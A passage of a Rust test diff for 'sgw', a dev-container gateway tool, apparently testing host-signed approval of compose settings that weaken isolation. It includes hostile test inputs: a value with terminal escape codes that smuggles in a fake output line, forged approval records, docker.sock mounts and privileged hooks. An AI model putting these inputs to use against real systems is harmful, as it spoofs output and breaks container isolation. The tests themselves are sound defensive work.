+    assert!(oneshot_line(&log, "list").is_none(), "{log}");
+    assert!(oneshot_line(&log, "observe").is_some(), "{log}");
+    assert!(log.contains(" up -d --force-recreate"), "{log}");
+}
+
+#[test]
+fn an_approval_that_cannot_be_recorded_is_said_and_the_command_goes_on() {
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "unsafe-a.json")
+        .output()
+        .unwrap();
+    let h = approve_hash(&text(&out).1);
+    // a gateway image from before the approvals: nothing can be read or recorded
+    let f = fixture();
+    let out = unsafe_cmd(
+        &f,
+        &["recreate", "--no-unlock", "--approve", &h],
+        "unsafe-a.json",
+    )
+    .env("FAKE_NO_APPROVALS", "1")
+    .output()
+    .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(0), "{stdout}{stderr}");
+    assert!(
+        stderr.contains(
+            "The gateway (0.3.2-beta.6) cannot store approvals: they are asked at every run until the gateway is updated (sgw update --apply)"
+        ),
+        "{stderr}"
+    );
+    assert!(!stderr.contains("could not be read"), "{stderr}");
+    assert!(
+        stderr.contains("for this run only: not recorded, so the next run asks again"),
+        "{stderr}"
+    );
+    assert!(log(&f).contains(" up -d --force-recreate"));
+    // and without --approve and a terminal: asked, never let through
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "unsafe-a.json")
+        .env("FAKE_NO_APPROVALS", "1")
+        .output()
+        .unwrap();
+    assert_eq!(out.status.code(), Some(1), "{}", text(&out).1);
+    assert!(!log(&f).contains(" up -d"), "{}", log(&f));
+
+    // no data volume yet: none is created by asking
+    let f = fixture();
+    let out = unsafe_cmd(
+        &f,
+        &["recreate", "--no-unlock", "--approve", &h],
+        "unsafe-a.json",
+    )
+    .env("FAKE_NO_VOLUME", "1")
+    .output()
+    .unwrap();
+    let (_, stderr) = text(&out);
+    assert!(out.status.success(), "{stderr}");
+    assert!(
+        stderr.contains("the gateway's data volume gateway-data-sgw-sample is not there yet"),
+        "{stderr}"
+    );
+    assert!(!log(&f).contains("run --rm"), "{}", log(&f));
+}
+
+#[test]
+fn settings_that_change_while_the_gateway_is_recreated_are_said_loudly() {
+    let f = fixture();
+    let out = sgw(&f, &["recreate", "--no-unlock"])
+        .env("FAKE_BASELINE_JSON", compose_fixture("baseline.json"))
+        .env("FAKE_COMPOSE_JSON", compose_fixture("baseline.json"))
+        .env("FAKE_PER_SERVICE", "1")
+        .env("FAKE_COMPOSE_JSON_LATER", compose_fixture("unsafe-a.json"))
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains("WARNING: the compose settings changed while sgw recreate ran"),
+        "{stderr}"
+    );
+    assert!(stderr.contains("  + dev networks internet"), "{stderr}");
+    assert!(stdout.contains("recreated: sekimore-gw"), "{stdout}");
+}
+
+#[test]
+fn update_apply_checks_what_the_next_start_uses_before_writing() {
+    let f = fixture();
+    let dir = f._tmp.path().join("upd");
+    assert!(sgw(&f, &["init", dir.to_str().unwrap()])
+        .output()
+        .unwrap()
+        .status
+        .success());
+    // something to write: post-create.sh as an older sgw wrote it
+    let post_create = dir.join(".devcontainer/scripts/post-create.sh");
+    let older = "#!/bin/sh\n# post-create of an older version\n";
+    std::fs::write(&post_create, older).unwrap();
+    record(&dir, ".devcontainer/scripts/post-create.sh", &sha(older));
+    let run = |extra: &[&str]| {
+        let mut args = vec!["update", "--apply", "--offline", "--yes"];
+        args.extend_from_slice(extra);
+        unsafe_cmd(&f, &args, "unsafe-a.json")
+            .current_dir(&dir)
+            .env("FAKE_WD", dir.join(".devcontainer"))
+            .output()
+            .unwrap()
+    };
+    let out = run(&[]);
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains("Approve them with: sgw update --apply --offline --yes --approve "),
+        "{stderr}"
+    );
+    assert!(stderr.contains("Nothing was changed."), "{stderr}");
+    assert_eq!(std::fs::read_to_string(&post_create).unwrap(), older);
+    // what was read: sgw's files as this run would write them, and the project's own
+    let log = log(&f);
+    let next = log
+        .lines()
+        .find(|l| l.contains("/.sgw-next.docker-compose.yml"))
+        .expect(&log);
+    assert!(
+        next.starts_with("compose --profile * -p upd_devcontainer ")
+            && next.contains("/.sgw-next.docker-compose.relay.yml -f ")
+            && next.ends_with("/.devcontainer/compose.local.yml config --format json"),
+        "{next}"
+    );
+
+    let h = approve_hash(&stderr);
+    let out = run(&["--approve", &h]);
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(0), "{stdout}{stderr}");
+    assert_ne!(std::fs::read_to_string(&post_create).unwrap(), older);
+    assert!(oneshot_line(&crate::log(&f), "add").is_some());
+}
+
+#[test]
+fn approve_belongs_to_update_apply() {
+    let f = fixture();
+    let out = sgw(&f, &["update", "--approve", "0123456789ab"])
+        .output()
+        .unwrap();
+    assert_eq!(out.status.code(), Some(2));
+    assert!(text(&out).1.contains("--apply"), "{}", text(&out).1);
+}
+
+#[test]
+fn verify_fails_on_unapproved_settings_and_warns_on_approved_ones() {
+    let item = "compose: settings that weaken isolation are approved on the host (#741)";
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["verify"], "unsafe-a.json")
+        .output()
+        .unwrap();
+    let (stdout, _) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}");
+    assert!(stdout.contains(&format!("== {item}")), "{stdout}");
+    assert!(
+        stdout.contains("  + sekimore-gw ports {\"mode\":\"ingress\",\"protocol\":\"tcp\",\"published\":\"8090\""),
+        "{stdout}"
+    );
+    assert!(
+        stdout.contains(
+            "❌ FAIL: not approved on this host — approve them with: sgw recreate --approve "
+        ),
+        "{stdout}"
+    );
+    // approved: a warning that lists them
+    approved_hash(&f, "unsafe-a.json");
+    let out = unsafe_cmd(&f, &["verify"], "unsafe-a.json")
+        .output()
+        .unwrap();
+    let (stdout, _) = text(&out);
+    assert!(
+        stdout.contains("WARN: approved on this host: the settings above weaken isolation"),
+        "{stdout}"
+    );
+    assert!(
+        stdout.contains("  + sekimore-gw cap_add \"SYS_PTRACE\""),
+        "{stdout}"
+    );
+    assert!(!stdout.contains("not approved on this host"), "{stdout}");
+    // nothing unsafe: one line
+    let f = fixture();
+    let out = sgw(&f, &["verify"]).output().unwrap();
+    assert!(
+        text(&out).0.contains(&format!("OK   {item}")),
+        "{}",
+        text(&out).0
+    );
+}
+
+/// #741 decision 1: a row in the gateway's database is an approval only with the host's
+/// signature for this project. dev can write the database (a Rebuild runs compose.local.yml
+/// without sgw) and can compute the hash, but not the signature.
+#[test]
+fn a_row_without_the_hosts_signature_for_this_project_is_no_approval() {
+    // another project on this host, which approved exactly these settings
+    let other = fixture();
+    let full = approved_hash(&other, "unsafe-a.json");
+    let theirs = std::fs::read_to_string(format!("{}.approved", other.log.display())).unwrap();
+    let f = fixture();
+    // this host's key, so only the project differs
+    let key_dir = f._tmp.path().join("host-config/sgw");
+    std::fs::create_dir_all(&key_dir).unwrap();
+    std::fs::copy(
+        other._tmp.path().join("host-config/sgw/approvals.key"),
+        key_dir.join("approvals.key"),
+    )
+    .unwrap();
+    for rows in [
+        format!("[{{\"hash\":\"{full}\"}}]"),
+        format!("[{{\"hash\":\"{full}\",\"mac\":\"{}\"}}]", "0".repeat(64)),
+        format!("[{}]", theirs.trim()),
+    ] {
+        fresh_log(&f);
+        let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "unsafe-a.json")
+            .env("FAKE_APPROVALS", &rows)
+            .output()
+            .unwrap();
+        let (stdout, stderr) = text(&out);
+        assert_eq!(out.status.code(), Some(1), "{rows}: {stdout}{stderr}");
+        assert!(
+            stderr.contains(&format!("--approve {}", &full[..24])),
+            "{stderr}"
+        );
+        assert!(!stdout.contains("approved ("), "{stdout}");
+        assert!(!log(&f).contains(" up -d"), "{}", log(&f));
+    }
+    // verify says the same
+    fresh_log(&f);
+    let out = unsafe_cmd(&f, &["verify"], "unsafe-a.json")
+        .env("FAKE_APPROVALS", format!("[{}]", theirs.trim()))
+        .output()
+        .unwrap();
+    assert!(
+        text(&out).0.contains("FAIL: not approved on this host"),
+        "{}",
+        text(&out).0
+    );
+    // an approval that is not found signed afterwards is not said to be recorded
+    let g = fixture();
+    let out = unsafe_cmd(
+        &g,
+        &["recreate", "--no-unlock", "--approve", &full[..24]],
+        "unsafe-a.json",
+    )
+    .env("FAKE_ADD_LOST", "1")
+    .output()
+    .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert!(
+        !stdout.contains("recorded in the gateway's data volume"),
+        "{stdout}"
+    );
+    assert!(
+        stderr.contains("no approval signed by this host is found there afterwards"),
+        "{stderr}"
+    );
+}
+
+/// #741: what runs is checked against the files: a container Compose did not make from them as
+/// they are now (a Rebuild with a compose.local.yml put back since) fails verify.
+#[test]
+fn verify_fails_when_a_running_container_was_not_made_from_these_files() {
+    let item = "compose: settings that weaken isolation are approved on the host (#741)";
+    let f = fixture();
+    let same = sgw(&f, &["verify"])
+        .env("FAKE_CONFIG_HASHES", "sekimore-gw aaa\ndev bbb\n")
+        .env("FAKE_RUNNING_HASHES", "sekimore-gw\taaa\ndev\tbbb\n")
+        .output()
+        .unwrap();
+    assert!(
+        text(&same).0.contains(&format!("OK   {item}")),
+        "{}",
+        text(&same).0
+    );
+    let f = fixture();
+    let out = sgw(&f, &["verify"])
+        .env("FAKE_CONFIG_HASHES", "sekimore-gw aaa\ndev bbb\n")
+        .env(
+            "FAKE_RUNNING_HASHES",
+            "sekimore-gw\taaa\ndev\tccc\nextra\tddd\n",
+        )
+        .output()
+        .unwrap();
+    let (stdout, _) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}");
+    assert!(
+        stdout.contains(
+            "FAIL: running, but not made from the compose files as they are now: dev, extra"
+        ),
+        "{stdout}"
+    );
+    assert!(log(&f).contains("config --hash *"), "{}", log(&f));
+    // dev, made by Dev Containers with a file of its own: read with its own files
+    let f = fixture();
+    let out = sgw(&f, &["verify"])
+        .env("FAKE_CONFIG_HASHES", "sekimore-gw aaa\ndev bbb\n")
+        .env("FAKE_CONFIG_HASHES_OVERRIDE", "sekimore-gw aaa\ndev own\n")
+        .env(
+            "FAKE_RUNNING_HASHES",
+            "sekimore-gw\taaa\t\t\t\ndev\town\t/p/docker-compose.yml,/p/override.yml\t/p\t\n",
+        )
+        .output()
+        .unwrap();
+    assert!(
+        text(&out).0.contains(&format!("OK   {item}")),
+        "{}",
+        text(&out).0
+    );
+    assert!(
+        log(&f).contains("-f /p/docker-compose.yml -f /p/override.yml config --hash *"),
+        "{}",
+        log(&f)
+    );
+    // its files gone: what runs cannot be told
+    let f = fixture();
+    let out = sgw(&f, &["verify"])
+        .env("FAKE_CONFIG_HASHES", "sekimore-gw aaa\n")
+        .env(
+            "FAKE_RUNNING_HASHES",
+            "sekimore-gw\taaa\t\t\t\ndev\tx\t/p/gone.yml\t/p\t\n",
+        )
+        .output()
+        .unwrap();
+    assert!(
+        text(&out)
+            .0
+            .contains("as they are now: dev (its compose files cannot be read now)"),
+        "{}",
+        text(&out).0
+    );
+}
+
+/// #741 decision 2: an env file of the host's, outside the project, is asked about; Compose
+/// leaves it out of the resolved configuration, so it is read unresolved.
+#[test]
+fn an_env_file_outside_the_project_is_asked_about() {
+    let f = fixture();
+    let unresolved =
+        r#"{"services":{"dev":{"env_file":[{"path":"/elsewhere/.env","required":true}]}}}"#;
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_UNRESOLVED_JSON", unresolved)
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains("  + dev env_file /elsewhere/.env\n"),
+        "{stderr}"
+    );
+    assert!(
+        log(&f).contains("config --format json --no-env-resolution"),
+        "{}",
+        log(&f)
+    );
+    // inside the project: not a question
+    let f = fixture();
+    let inside = unresolved.replace("/elsewhere", &f.project.display().to_string());
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_UNRESOLVED_JSON", inside)
+        .output()
+        .unwrap();
+    assert!(out.status.success(), "{}", text(&out).1);
+}
+
+/// #741: a value with control characters is shown escaped: it cannot move the cursor over the
+/// lines above it or make a line of its own.
+#[test]
+fn a_control_character_in_a_setting_is_shown_escaped() {
+    let mut cfg: serde_json::Value =
+        serde_json::from_str(&compose_fixture("baseline.json")).unwrap();
+    cfg["services"]["sekimore-gw"]["environment"]["SEKIMORE_X"] =
+        serde_json::Value::String("ok\u{1b}[2A\u{1b}[J\n- fake".into());
+    // printf %b in the fake would read the JSON's backslashes: doubled
+    let json = cfg.to_string().replace('\\', "\\\\");
+    let f = fixture();
+    let out = sgw(&f, &["recreate", "--no-unlock"])
+        .env("FAKE_BASELINE_JSON", compose_fixture("baseline.json"))
+        .env("FAKE_COMPOSE_JSON", json)
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains(r"  + sekimore-gw environment SEKIMORE_X=ok\u{1b}[2A\u{1b}[J\u{a}- fake"),
+        "{stderr}"
+    );
+    assert!(!stderr.contains('\u{1b}'), "{stderr:?}");
+    assert!(!stderr.lines().any(|l| l == "- fake"), "{stderr}");
+}
+
+/// #741 decision 1: sgw's own files are read with no variable of the project's `.env` but the id
+/// the volumes are named by, and that id is the one the host first saw: `.env`, which dev can
+/// write, does not choose the gateway's volume afterwards.
+#[test]
+fn the_baseline_is_read_without_the_projects_env_and_keeps_the_first_id() {
+    let f = fixture();
+    let env = f.project.join(".devcontainer/.env");
+    std::fs::write(
+        &env,
+        "DEVCONTAINER_ID=first\nSEKIMORE_AGENT_SOCK=/home/someone/.ssh/agent.sock\n",
+    )
+    .unwrap();
+    let run = || {
+        fresh_log(&f);
+        sgw(&f, &["recreate", "--no-unlock"]).output().unwrap();
+        log(&f)
+    };
+    let first = run();
+    assert!(
+        first.contains("BASEENV: DEVCONTAINER_ID=first \n"),
+        "{first}"
+    );
+    assert!(!first.contains("SEKIMORE_AGENT_SOCK"), "{first}");
+    std::fs::write(&env, "DEVCONTAINER_ID=second\n").unwrap();
+    let again = run();
+    assert!(
+        again.contains("BASEENV: DEVCONTAINER_ID=first \n"),
+        "{again}"
+    );
+    // the record is the host's: in sgw's directory there, not in the project
+    let records = f._tmp.path().join("host-config/sgw/projects");
+    assert_eq!(std::fs::read_dir(&records).unwrap().count(), 1);
+    // a record not signed with the host's key is not believed: the id is read again
+    let rec = std::fs::read_dir(&records)
+        .unwrap()
+        .next()
+        .unwrap()
+        .unwrap()
+        .path();
+    let text = std::fs::read_to_string(&rec)
+        .unwrap()
+        .replace("\"first\"", "\"forged\"");
+    std::fs::write(&rec, text).unwrap();
+    let forged = run();
+    assert!(!forged.contains("DEVCONTAINER_ID=forged"), "{forged}");
+}
+
+/// No gateway running: the command fails as it did before the check, not as an unreadable
+/// compose.
+#[test]
+fn without_a_running_gateway_the_check_is_not_what_fails() {
+    for cmd in [&["recreate"][..], &["restart"]] {
+        let f = fixture();
+        let out = unsafe_cmd(&f, cmd, "unsafe-a.json")
+            .env("FAKE_WD", "/elsewhere/.devcontainer")
+            .output()
+            .unwrap();
+        let (stdout, stderr) = text(&out);
+        assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+        assert!(stderr.contains("sgw: no running container"), "{stderr}");
+        assert!(!stderr.contains("docker compose config"), "{stderr}");
+        assert!(!log(&f).contains("config --format json"), "{}", log(&f));
+    }
+}
+
 /// #756: dev's git config as `sgw-agent setup` leaves it, under `home/` for FAKE_GIT_HOME: signing
 /// off, or on with `signing.pub` and no signing socket in the env file.
 fn git_home(signing: bool) -> tempfile::TempDir {
@@ -6397,5 +7375,588 @@ fn a_huge_file_at_devs_key_path_is_refused() {
             .lines()
             .any(|l| l == "OK   dev: relay token (sekimore whoami) [dev.relay.api]"),
         "{stdout}"
+    );
+}
+
+/// The spec's swap case: the running gateway (as a Rebuild left it) has its /data on another
+/// volume than sgw's files name. The approvals are not read at all, though the volume sgw's files
+/// name would answer the hash.
+#[test]
+fn a_running_gateway_on_another_data_volume_is_asked_again() {
+    let f = fixture();
+    let full = approved_hash(&f, "unsafe-a.json");
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "unsafe-a.json")
+        .env("FAKE_DATA_VOLUME", "other-data")
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains(
+            "could not be read, so they are asked again: the running gateway's /data is \
+             other-data, not gateway-data-sgw-sample as sgw's own files say"
+        ),
+        "{stderr}"
+    );
+    assert!(
+        stderr.contains(&format!("--approve {}", &full[..24])),
+        "{stderr}"
+    );
+    let log = log(&f);
+    assert!(oneshot_line(&log, "list").is_none(), "{log}");
+    assert!(!log.contains(" up -d"), "{log}");
+}
+
+/// #741 (review): dev, made by Dev Containers, may have been made with a file the gateway was
+/// not (a Rebuild with one added to devcontainer.json). Its settings are checked too.
+#[test]
+fn a_file_only_dev_was_made_with_is_checked() {
+    let f = fixture();
+    let extra = f.project.join(".devcontainer/dev-extra.yml");
+    std::fs::write(&extra, "services: {}\n").unwrap();
+    // Dev Containers' own, outside the project (with the same name, so the fake would answer)
+    let generated = f._tmp.path().join("generated/dev-extra.yml");
+    std::fs::create_dir_all(generated.parent().unwrap()).unwrap();
+    std::fs::write(&generated, "services: {}\n").unwrap();
+    let running = |file: &Path| {
+        format!(
+            "sekimore-gw\taaa\t\t\t\ndev\tbbb\t{},{}\t/p\t\n",
+            "/p/docker-compose.yml",
+            file.display()
+        )
+    };
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_RUNNING_HASHES", running(&generated))
+        .env("FAKE_CONFIG_HASHES", "sekimore-gw aaa\n")
+        .env("FAKE_COMPOSE_JSON_EXTRA", compose_fixture("unsafe-a.json"))
+        .output()
+        .unwrap();
+    assert!(out.status.success(), "{}", text(&out).1);
+    // read for its config hash (what runs), never for the settings
+    assert!(
+        !log(&f)
+            .lines()
+            .any(|l| l.contains(&generated.display().to_string())
+                && l.contains("config --format json")),
+        "{}",
+        log(&f)
+    );
+    fresh_log(&f);
+    // without the file: sgw's own settings, nothing to ask
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .output()
+        .unwrap();
+    assert!(out.status.success(), "{}", text(&out).1);
+    fresh_log(&f);
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_RUNNING_HASHES", running(&extra))
+        .env("FAKE_COMPOSE_JSON_EXTRA", compose_fixture("unsafe-a.json"))
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains("  + dev volumes /var/run/docker.sock:/var/run/docker.sock:rw"),
+        "{stderr}"
+    );
+    assert!(
+        log(&f).contains(&format!("-f {} config --format json", extra.display())),
+        "{}",
+        log(&f)
+    );
+    assert!(!log(&f).contains(" up -d"), "{}", log(&f));
+}
+
+/// #741 (review): a variable of the host's the project's files put in (the host's value wins
+/// over .env) is asked about; one sgw's own files use is not.
+#[test]
+fn a_host_variable_in_the_projects_files_is_asked_about() {
+    let f = fixture();
+    let raw = r#"{"services":{"dev":{"environment":{"A":"${SGW_TEST_HOST_VAR}","B":"${DEVCONTAINER_ID}"}}}}"#;
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_RAW_JSON", raw)
+        .env("SGW_TEST_HOST_VAR", "/home/user")
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains("  + (compose) host variable SGW_TEST_HOST_VAR"),
+        "{stderr}"
+    );
+    assert!(
+        !stderr.contains("host variable DEVCONTAINER_ID"),
+        "{stderr}"
+    );
+    assert!(log(&f).contains("config --format json --no-interpolate"));
+}
+
+/// #741 (review): a project sgw has no record of on this host (one made before, or a new clone)
+/// is warned about until `update --apply` records it, even when nothing changes.
+#[test]
+fn a_project_with_no_record_is_warned_about_until_update_apply() {
+    let f = fixture();
+    let p = f._tmp.path().join("norec");
+    assert!(sgw(&f, &["init", p.to_str().unwrap()])
+        .output()
+        .unwrap()
+        .status
+        .success());
+    let _ = std::fs::remove_dir_all(f._tmp.path().join("host-config/sgw/projects"));
+    let run = |args: &[&str]| {
+        let out = sgw(&f, args)
+            .current_dir(&p)
+            .env("FAKE_WD", p.join(".devcontainer"))
+            .output()
+            .unwrap();
+        let (o, e) = text(&out);
+        (out.status.code(), o, e)
+    };
+    let (_, _, stderr) = run(&["check"]);
+    assert!(stderr.contains("sgw has no record of writing"), "{stderr}");
+    let (code, _, stderr) = run(&["update", "--apply", "--offline"]);
+    assert_eq!(code, Some(0), "{stderr}");
+    let (_, _, stderr) = run(&["check"]);
+    assert!(!stderr.contains("sgw has no record"), "{stderr}");
+}
+
+/// The baseline with `change` made to it, as Compose would print the project's files.
+fn compose_with(change: impl FnOnce(&mut serde_json::Value)) -> String {
+    let mut v: serde_json::Value = serde_json::from_str(&compose_fixture("baseline.json")).unwrap();
+    change(&mut v);
+    v.to_string()
+}
+
+/// #741 (review): a service of the project's with a key that is not on the list of plain ones
+/// is asked about: `provider:` runs a program on the host at `up`, `use_api_socket:` hands the
+/// container the Docker socket. And docker is never run from the project.
+#[test]
+fn a_provider_or_the_api_socket_is_asked_about() {
+    let f = fixture();
+    let merged = compose_with(|v| {
+        v["services"]["tool"] = serde_json::json!({
+            "provider": {"type": "sh", "options": {"x": ["1"]}}
+        });
+        v["services"]["dev"]["use_api_socket"] = serde_json::json!(true);
+        v["services"]["dev"]["post_start"] =
+            serde_json::json!([{"command": ["id"], "privileged": true}]);
+    });
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_COMPOSE_JSON", &merged)
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    for l in [
+        "  + tool provider options={\"x\":[\"1\"]}",
+        "  + tool provider type=sh",
+        "  + dev use_api_socket true",
+        "  + dev post_start {\"command\":[\"id\"],\"privileged\":true}",
+    ] {
+        assert!(stderr.contains(l), "{l}\n{stderr}");
+    }
+    let log = log(&f);
+    assert!(!log.contains(" up -d"), "{log}");
+    assert!(!log.contains("CWD="), "{log}");
+}
+
+/// #741 (review): a value the host's environment puts in (by `${NAME}`, or a bare `NAME`), under a
+/// name that does not look secret, is never shown, nor written to the gateway's database that
+/// dev and the Web UI read: it is there as `(hidden <tag>)` before anyone answers.
+#[test]
+fn a_value_from_the_hosts_environment_is_never_shown_or_stored() {
+    let f = fixture();
+    let secret = "s3cr3t-from-the-host";
+    let bare = "an0ther-host-value";
+    let merged = compose_with(|v| {
+        v["services"]["sekimore-gw"]["environment"]["UPSTREAM_HINT"] = serde_json::json!(secret);
+        v["services"]["tool"] = serde_json::json!({
+            "image": "example.com/tool:1",
+            "network_mode": "host",
+            "environment": {"PLAIN_NAME": bare}
+        });
+    });
+    let raw = r#"{"services":{"sekimore-gw":{"environment":{"UPSTREAM_HINT":"${SGW_TEST_UPSTREAM}"}},"tool":{"environment":["PLAIN_NAME"]}}}"#;
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_COMPOSE_JSON", &merged)
+        .env("FAKE_RAW_JSON", raw)
+        .env("SGW_TEST_UPSTREAM", secret)
+        .env("PLAIN_NAME", bare)
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains("  + sekimore-gw environment UPSTREAM_HINT=(hidden "),
+        "{stderr}"
+    );
+    assert!(
+        stderr.contains("  + (compose) host variable PLAIN_NAME"),
+        "{stderr}"
+    );
+    assert!(
+        stderr.contains("  + (compose) host variable SGW_TEST_UPSTREAM"),
+        "{stderr}"
+    );
+    let log = log(&f);
+    assert!(log.contains("approvals observe "), "{log}");
+    for v in [secret, bare] {
+        assert!(!stdout.contains(v) && !stderr.contains(v), "{v}: {stderr}");
+        assert!(!log.contains(v), "{v} reached docker: {log}");
+    }
+}
+
+/// #741 (review): files changed between the check and `up`, and put back before the check after
+/// it, are caught: what runs was not made from them.
+#[test]
+fn files_swapped_while_up_ran_fail_the_recreate() {
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env(
+            "FAKE_CONFIG_HASHES",
+            "sekimore-gw aaa\nsekimore-github ccc\n",
+        )
+        .env("FAKE_RUNNING_HASHES", "sekimore-gw\taaa\t\t\t\n")
+        .env(
+            "FAKE_RUNNING_HASHES_LATER",
+            "sekimore-gw\tzzz\t\t\t\ndev\tdrifted\t\t\t\n",
+        )
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains(
+            "a running container was not made from the compose files as they are now (sekimore-gw)"
+        ),
+        "{stderr}"
+    );
+    // the same, made from these files: nothing said
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_CONFIG_HASHES", "sekimore-gw aaa\n")
+        .env("FAKE_RUNNING_HASHES_LATER", "sekimore-gw\taaa\t\t\t\n")
+        .output()
+        .unwrap();
+    assert!(out.status.success(), "{}", text(&out).1);
+}
+
+/// #741 (review): the approvals' image is run by its registry's digest, never pulled at every
+/// check; one with no such digest (built or tagged here) is pulled once, and never run as it is.
+#[test]
+fn the_approvals_image_without_a_registry_digest_is_never_run() {
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "unsafe-a.json")
+        .env("FAKE_NO_DIGEST", "1")
+        .output()
+        .unwrap();
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains("has no digest of its registry's on this host"),
+        "{stderr}"
+    );
+    let log = log(&f);
+    assert!(
+        log.contains("pull --quiet ghcr.io/amakata/sekimore-gw:0.3.2-beta.6"),
+        "{log}"
+    );
+    assert!(oneshot_line(&log, "list").is_none(), "{log}");
+    assert!(oneshot_line(&log, "observe").is_none(), "{log}");
+}
+
+/// #741 (re-review): a project's service that builds an image under the name sgw's files run
+/// the gateway from (`image:` or `build.tags`, with `pull_policy: build`) replaces the gateway's
+/// image at the next `up`: asked about.
+#[test]
+fn an_image_by_the_name_of_sgws_is_asked_about() {
+    for (what, tool) in [
+        (
+            "  + tool image ghcr.io/amakata/sekimore-gw:0.3.2-beta.6",
+            serde_json::json!({
+                "image": "ghcr.io/amakata/sekimore-gw:0.3.2-beta.6",
+                "build": {"context": "/home/user/proj/gw", "dockerfile": "Dockerfile"},
+                "pull_policy": "build",
+                "networks": {"internal-net": {}}
+            }),
+        ),
+        (
+            "  + tool build tags ghcr.io/amakata/sekimore-gw:0.3.2-beta.6",
+            serde_json::json!({
+                "image": "example.com/tool:1",
+                "build": {"context": "/home/user/proj/gw",
+                          "tags": ["ghcr.io/amakata/sekimore-gw:0.3.2-beta.6"]},
+                "networks": {"internal-net": {}}
+            }),
+        ),
+    ] {
+        let f = fixture();
+        let merged = compose_with(|v| v["services"]["tool"] = tool);
+        let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+            .env("FAKE_COMPOSE_JSON", &merged)
+            .output()
+            .unwrap();
+        let (stdout, stderr) = text(&out);
+        assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+        assert!(stderr.contains(what), "{what}\n{stderr}");
+        assert!(!log(&f).contains(" up -d"), "{}", log(&f));
+    }
+    // and pull_policy, wherever
+    let f = fixture();
+    let merged = compose_with(|v| v["services"]["dev"]["pull_policy"] = serde_json::json!("build"));
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
+        .env("FAKE_COMPOSE_JSON", &merged)
+        .output()
+        .unwrap();
+    assert!(
+        text(&out).1.contains("  + dev pull_policy build"),
+        "{}",
+        text(&out).1
+    );
+}
+
+/// #741 (re-review): a gateway (or sidecar) running from an image its registry did not give, one
+/// built or tagged on this host, fails verify and the check after `recreate`.
+#[test]
+fn a_gateway_from_an_image_built_here_fails() {
+    let item = "compose: settings that weaken isolation are approved on the host (#741)";
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["verify"], "baseline.json")
+        .env("FAKE_RUNNING_IMAGES", "sekimore-gw\tcid123\ndev\tcid123\n")
+        .env("FAKE_BUILT_HERE", "1")
+        .output()
+        .unwrap();
+    let said = text(&out).0;
+    assert!(
+        said.contains(
+            "FAIL: running, but not made from the compose files as they are now: sekimore-gw (its image did not come from its registry: built or tagged on this host)"
+        ),
+        "{said}"
+    );
+    assert!(!said.contains(&format!("OK   {item}")), "{said}");
+    assert!(!said.contains("dev (its image"), "{said}");
+    // pulled from its registry: nothing said
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["verify"], "baseline.json")
+        .env("FAKE_RUNNING_IMAGES", "sekimore-gw\tcid123\n")
+        .output()
+        .unwrap();
+    assert!(
+        text(&out).0.contains(&format!("OK   {item}")),
+        "{}",
+        text(&out).0
+    );
+    // after recreate
+    let f = fixture();
+    let out = unsafe_cmd(&f, &["recreate", "--no-unlock"], "baseline.json")
